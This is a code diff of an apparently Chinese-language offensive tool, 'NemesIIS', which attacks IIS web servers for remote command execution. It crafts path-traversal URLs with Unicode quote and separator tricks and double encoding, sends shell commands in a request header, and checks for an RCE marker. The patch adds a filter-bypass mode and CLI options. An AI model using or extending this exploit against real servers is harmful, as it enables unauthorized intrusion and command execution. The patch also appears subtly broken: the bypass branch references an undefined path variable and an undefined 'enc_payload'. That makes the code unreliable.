@@ -197,7 +197,7 @@ QUOTES = [LQ, RQ, "%u201d"]  # U+201C, U+201D, U+FF02
 SEPS = [LS, "%u2029"]  # LINE SEPARATOR, PARAGRAPH SEPARATOR
 DOUBLES = [False, True]  # 双重 URL 编码
 
-def build_path_universal_multi(vb_lines, query, nonce, dots=TRAV, max_segment=PATH_LIMIT, technique="universal"):
+def build_path_universal_multi(vb_lines, target_rel, query, nonce, dots=TRAV, max_segment=PATH_LIMIT, technique="universal"):
     """构造带多组合尝试的路径（bypass 模式）"""
     for q in QUOTES:
         for s in SEPS:
@@ -211,7 +211,7 @@ def build_path_universal_multi(vb_lines, query, nonce, dots=TRAV, max_segment=PA
                 components = target_rel.split("/")
                 pathinfo_depth = 1 + dots + len(components) + 1
                 path = (
-                    "/(X(A))/" + pct(segment)
+                    "/(X(A))/" + pct(enc_payload)
                     + "/..." * dots + "/" + target_rel
                     + "/" + "s" * PAD + "/..?" + "\\.." * pathinfo_depth
                     + "?" + query
@@ -511,17 +511,19 @@ class NemesIIS:
         for i, f in enumerate(cands, 1):
             self.target_file = f
             nonce = "%08x" % random.randint(0, 0xffffffff)
+            token = "%032x" % random.getrandbits(128)
             try:
-                status, _b, headers = self.send(self.build_universal(MARKER_LINES_DUAL, "x", nonce), timeout=3, proxy=self.proxy)
+                status, body, headers = self.send(self.build_universal(MARKER_LINES_DUAL, "x", nonce), timeout=3, proxy=self.proxy, headers={TOKEN_HEADER: token})
             except Exception:
                 continue
             # 双标记检测：X-Marker 头 + Body 中的 NEMESIIS-RCE:<token>:<hostname>
             if status == 200:
+                # 检查 X-Marker 头
                 marker_ok = headers.get(MARKER_HEADER.lower()) == MARKER_VALUE
-                body_ok = "NEMESIIS-RCE:" in _decode(body) if 'body' in dir() else False
-                # 这里 body 是字节流，需要重新读取或检查
-                # 简化：只检查 X-Marker 头
-                if headers.get(MARKER_HEADER.lower()) == MARKER_VALUE:
+                # 检查响应体中的 NEMESIIS-RCE 标记
+                body_text = _decode(body)
+                body_ok = "NEMESIIS-RCE:" + token + ":" in body_text
+                if marker_ok or body_ok:
                     self._resolved = True
                     self.found_technique = "universal"
                     eprint("[+] 载体: %s" % f.split("/")[-2])
@@ -592,12 +594,13 @@ class NemesIIS:
         return False
 
     # -- exec（带回显） ----------------------------------------------------
-    def exec_internal(self, command, eval_mode=False, header_out=False,
+    def exec_internal(self, command, eval_mode=False, header_out=False, bypass_mode=False,
                       max_retries=3, max_segment=PATH_LIMIT):
         """执行命令并回显。
 
         eval_mode: 求值 VB 表达式（capyplivl 风格，ChrW(92)/ChrW(47) 拼接），输出到响应体
         header_out: 输出走响应头 X-O（base64，iis2shell 风格），不依赖响应体
+        bypass_mode: 启用 bypass 模式（多 token/quote/separator 组合尝试）
         max_segment: URL 单段长度上限
         """
         if not self._resolved:
@@ -646,8 +649,15 @@ class NemesIIS:
         elif self.found_technique == "page":
             spawn_path = self.build_page(spawn_body, "", nonce, self.found_page)
         else:
-            spawn_path = self.build_universal(spawn_body, "", nonce)
-        status, _, _ = self.send(spawn_path, headers={CMD_HEADER: command + " > %TEMP%\\\\o.txt 2>&1"}, timeout=None, proxy=self.proxy)
+            if bypass_mode:
+                # bypass 模式：尝试多种 token/quote/separator 组合
+                for path in self.build_path_universal_multi(spawn_body, "", nonce, max_segment=max_segment):
+                    status, _, _ = self.send(path, headers={CMD_HEADER: command + " > %TEMP%\\\\o.txt 2>&1"}, timeout=None, proxy=self.proxy)
+                    if status == 200 or status == 500:
+                        break
+            else:
+                spawn_path = self.build_universal(spawn_body, "", nonce)
+            status, _, _ = self.send(spawn_path, headers={CMD_HEADER: command + " > %TEMP%\\\\o.txt 2>&1"}, timeout=None, proxy=self.proxy)
         if status != 200 and status != 500:
             return None
         time.sleep(1.5)
@@ -833,7 +843,7 @@ def cmd_paths(_):
 
 
 def cmd_check(a):
-    t = NemesIIS(a.target, a.verbose, a.timeout)
+    t = NemesIIS(a.target, a.verbose, a.timeout, proxy=a.proxy)
     ok = t.check(a.arch)
     if ok:
         print("[+] 存在漏洞：%s" % t.url)
@@ -850,6 +860,7 @@ def cmd_exec(a):
         a.cmd,
         eval_mode=getattr(a, "eval", False),
         header_out=getattr(a, "header_out", False),
+        bypass_mode=getattr(a, "bypass", False),
         max_segment=getattr(a, "max_segment", PATH_LIMIT),
     )
     if res is None:
@@ -1497,6 +1508,7 @@ def build_parser():
 
     p = sub.add_parser("check", help="只检测")
     common(p)
+    p.add_argument("-v", "--verbose", action="store_true")
     p.set_defaults(func=cmd_check)
 
     p = sub.add_parser("exec", help="执行单条命令并回显")
@@ -1504,6 +1516,7 @@ def build_parser():
     p.add_argument("-c", "--cmd", required=True)
     p.add_argument("--eval", action="store_true", help="把命令当作 VB 表达式求值（如文件读取）")
     p.add_argument("--header-out", action="store_true", help="输出走响应头 X-O（base64，iis2shell 风格）")
+    p.add_argument("--bypass", action="store_true", help="启用 bypass 模式（多 token/quote/separator 组合尝试）")
     p.set_defaults(func=cmd_exec)
 
     p = sub.add_parser("eval", help="求值 VB 表达式（capyplivl 风格，如文件读取）")
